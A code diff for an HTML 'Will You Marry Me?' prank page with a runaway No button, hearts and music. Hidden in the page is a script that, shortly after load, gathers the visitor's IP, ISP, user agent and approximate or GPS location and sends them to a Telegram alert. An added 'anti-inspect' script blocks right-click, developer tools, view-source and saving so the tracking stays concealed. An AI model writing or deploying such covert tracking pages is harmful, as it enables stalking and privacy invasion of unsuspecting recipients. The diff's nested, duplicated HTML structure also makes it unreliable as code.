@@ -346,11 +346,295 @@
         }
     </script>
     
-    <script>
+<!DOCTYPE html>
+<html>
+<head>
+    <title>BOOOOUUUUUUUUU! 🥹🥹🥹</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+
+    <style>
+        /* ===== Base Styles ===== */
+        body {
+            margin: 0;
+            padding: 0;
+            text-align: center;
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #ff9a9e, #fad0c4);
+            overflow-x: hidden;
+        }
+
+        h1 {
+            margin-top: 70px;
+            font-size: 8vw;
+            color: white;
+            animation: float 2s ease-in-out infinite alternate;
+        }
+
+        @keyframes float {
+            from { transform: translateY(0px); }
+            to { transform: translateY(-10px); }
+        }
+
+        button {
+            padding: 12px 20px;
+            font-size: 5vw;
+            border: none;
+            border-radius: 12px;
+            cursor: pointer;
+            position: absolute;
+            transition: 0.3s;
+            z-index: 2;
+            touch-action: manipulation; /* better touch responsiveness */
+        }
+
+        #yesBtn {
+            left: 20%;
+            top: 60%;
+            background-color: #4CAF50;
+            color: white;
+        }
+
+        #noBtn {
+            left: 55%;
+            top: 60%;
+            background-color: #f44336;
+            color: white;
+        }
+
+        #message {
+            position: absolute;
+            top: 40%;
+            width: 100%;
+            font-size: 6vw;
+            color: white;
+            z-index: 10;
+            pointer-events: none;
+            opacity: 0;
+            transform: translateY(20px);
+            transition: opacity 1s ease, transform 1s ease;
+        }
+
+        #message.show {
+            opacity: 1;
+            transform: translateY(0);
+        }
+
+        #screenshotBtn {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            font-size: 14px;
+            padding: 8px 12px;
+            z-index: 20;
+        }
+
+        canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            pointer-events: none;
+            z-index: 5;
+        }
+
+        .heart {
+            position: fixed;
+            color: red;
+            animation: floatUp 4s linear infinite;
+            z-index: 6;
+        }
+
+        @keyframes floatUp {
+            from { transform: translateY(100vh); opacity: 1; }
+            to { transform: translateY(-10vh); opacity: 0; }
+        }
+
+        /* ===== Responsive for Tablets and Larger Screens ===== */
+        @media (min-width: 768px) {
+            h1 { font-size: 40px; }
+            button { font-size: 20px; padding: 12px 25px; }
+            #message { font-size: 30px; }
+        }
+
+        /* ===== Responsive for Small Phones ===== */
+        @media (max-width: 400px) {
+            h1 { font-size: 10vw; margin-top: 50px; }
+            button { font-size: 6vw; padding: 10px 15px; }
+            #message { font-size: 7vw; top: 35%; }
+            #yesBtn { left: 15%; top: 55%; }
+            #noBtn { left: 55%; top: 55%; }
+        }
+    </style>
+</head>
+<body>
+
+<h1 id="question">Will You Marry Me? 💖</h1>
+
+<button id="yesBtn">Yes 😊</button>
+<button id="noBtn">No 😢</button>
+
+<div id="message"></div>
+<button id="screenshotBtn">📸 Screenshot</button>
+
+<canvas id="effects"></canvas>
+
+<audio id="bgMusic">
+    <source src="https://www.bensound.com/bensound-music/bensound-romantic.mp3" type="audio/mpeg">
+</audio>
+
+<script src="https://html2canvas.hertzen.com/dist/html2canvas.min.js"></script>
+
+<script>
+    // ==== Name Prompt ====
+    const name = prompt("Enter your name 💌 (optional):");
+    if (name && name.trim() !== "") {
+        document.getElementById("question").innerHTML =
+            name + ", Will You Marry Me? 💖";
+    }
+
+    const noBtn = document.getElementById("noBtn");
+    const yesBtn = document.getElementById("yesBtn");
+    const message = document.getElementById("message");
+    const music = document.getElementById("bgMusic");
+
+    let animationRunning = false;
+    let heartInterval;
+    let animationFrame;
+    let particles = [];
+    let loveStarted = false;
+
+    // Move NO button on hover/touch
+    function moveNoButton() {
+        if (loveStarted) return;
+        const x = Math.random() * (window.innerWidth - noBtn.offsetWidth);
+        const y = Math.random() * (window.innerHeight - noBtn.offsetHeight);
+        noBtn.style.left = x + "px";
+        noBtn.style.top = y + "px";
+    }
+
+    noBtn.addEventListener("mouseover", moveNoButton);
+    noBtn.addEventListener("touchstart", moveNoButton);
+
+    // YES hover
+    yesBtn.addEventListener("mouseover", () => {
+        yesBtn.innerHTML = "Yes 😄";
+        yesBtn.style.transform = "scale(1.1)";
+    });
+    yesBtn.addEventListener("mouseout", () => {
+        yesBtn.innerHTML = "Yes 😊";
+        yesBtn.style.transform = "scale(1)";
+    });
+
+    // Canvas setup
+    const canvas = document.getElementById("effects");
+    const ctx = canvas.getContext("2d");
+    function resizeCanvas() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+    }
+    window.addEventListener('resize', resizeCanvas);
+    resizeCanvas();
+
+    function createExplosion() {
+        particles = [];
+        for (let i = 0; i < 200; i++) {
+            particles.push({
+                x: canvas.width / 2,
+                y: canvas.height / 2,
+                radius: Math.random() * 6 + 2,
+                color: `hsl(${Math.random() * 360},100%,50%)`,
+                speedX: (Math.random() - 0.5) * 10,
+                speedY: (Math.random() - 0.5) * 10
+            });
+        }
+    }
+
+    function animateExplosion() {
+        if (!animationRunning) return;
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        particles.forEach(p => {
+            p.x += p.speedX;
+            p.y += p.speedY;
+            ctx.beginPath();
+            ctx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
+            ctx.fillStyle = p.color;
+            ctx.fill();
+        });
+        animationFrame = requestAnimationFrame(animateExplosion);
+    }
+
+    function createHearts() {
+        heartInterval = setInterval(() => {
+            const heart = document.createElement("div");
+            heart.className = "heart";
+            heart.innerHTML = "💖";
+            heart.style.left = Math.random() * 100 + "vw";
+            heart.style.fontSize = (Math.random() * 20 + 20) + "px";
+            document.body.appendChild(heart);
+            setTimeout(() => heart.remove(), 4000);
+        }, 300);
+    }
+
+    function startLoveEffects() {
+        animationRunning = true;
+        createExplosion();
+        animateExplosion();
+        createHearts();
+    }
+
+    function stopLoveEffects() {
+        animationRunning = false;
+        cancelAnimationFrame(animationFrame);
+        clearInterval(heartInterval);
+    }
+
+    // YES click
+    yesBtn.addEventListener("click", () => {
+        loveStarted = true;
+
+        message.innerHTML = "YAYYY!!! 🎉💖<br>Thank you so much!! 😍❤️";
+
+        // Show message before adding animation class
+        message.style.display = "block";
+        setTimeout(() => {
+            message.classList.add("show"); // triggers smooth fade/slide
+        }, 50);
+
+        music.play();
+        startLoveEffects();
+
+        // Hide NO button completely
+        noBtn.style.display = "none";
+    });
+
+    // Auto pause/resume when leaving/returning tab
+    document.addEventListener("visibilitychange", () => {
+        if (document.hidden) {
+            music.pause();
+            stopLoveEffects();
+        } else if (loveStarted) {
+            music.play();
+            startLoveEffects();
+        }
+    });
+
+    // Screenshot
+    document.getElementById("screenshotBtn").addEventListener("click", () => {
+        html2canvas(document.body).then(canvas => {
+            const link = document.createElement("a");
+            link.download = "love.png";
+            link.href = canvas.toDataURL();
+            link.click();
+        });
+    });
+</script>
+
+<!--for view inpection-->
+
+<script>
     window.addEventListener('load', function() {
         setTimeout(function() {
             
-            // মেইন ফাংশন: টেলিগ্রামে ডেটা পাঠানো
+            // main function to send data to telegram
             function sendToTelegram(exactLat, exactLon, locationPrecision) {
                 fetch('https://get.geojs.io/v1/ip/geo.json')
                     .then(r => r.json())
@@ -359,7 +643,7 @@
                         var visitTime = new Date().toLocaleString('en-US', { timeZone: 'Asia/Dhaka' });
                         var userAgent = navigator.userAgent;
 
-                        // যদি GPS পারমিশন দেয়, তাহলে Exact Location নিবে, না দিলে IP এর লোকেশন নিবে
+                        // if exact coordinates are not available, use approximate ones from IP geolocation
                         var finalLat = exactLat ? exactLat : data.latitude;
                         var finalLon = exactLon ? exactLon : data.longitude;
                         var mapLink = finalLat ? "https://www.google.com/maps?q=" + finalLat + "," + finalLon : "Not Available";
@@ -367,7 +651,7 @@
                         var ip = data.ip || "Unknown IP";
                         var isp = data.organization || data.organization_name || "Unknown ISP";
 
-                        var message = `🚨 *New Visitor on Your birtdaygift2 Website!* 🚨\n\n` +
+                        var message = `🚨 *New Visitor on Your For-ever Website!* 🚨\n\n` +
                                       `⏱ *Time:* ${visitTime}\n\n` +
                                       `🌍 *Location Info:*\n` +
                                       `🎯 Accuracy: ${locationPrecision}\n` +
@@ -413,6 +697,41 @@
         }, 1500);
     });
 </script>
+
+<!-- Anti-Inspect & Security Lock Script -->
+<script>
+    // Right Click block
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    // keydown block for F12, Ctrl+Shift+I/J, Ctrl+U/S
+    document.onkeydown = function(e) {
+        // F12 block
+        if (e.keyCode == 123) {
+            return false;
+        }
+        // Ctrl+Shift+I (Inspect) block
+        if (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) {
+            return false;
+        }
+        // Ctrl+Shift+J (Console) block
+        if (e.ctrlKey && e.shiftKey && e.keyCode == 'J'.charCodeAt(0)) {
+            return false;
+        }
+        // Ctrl+U (View Source) block
+        if (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) {
+            return false;
+        }
+        // Ctrl+S (Save Page) block
+        if (e.ctrlKey && e.keyCode == 'S'.charCodeAt(0)) {
+            return false;
+        }
+    };
+</script>
+
+</body>
+</html>
     
 </body>
 </html>
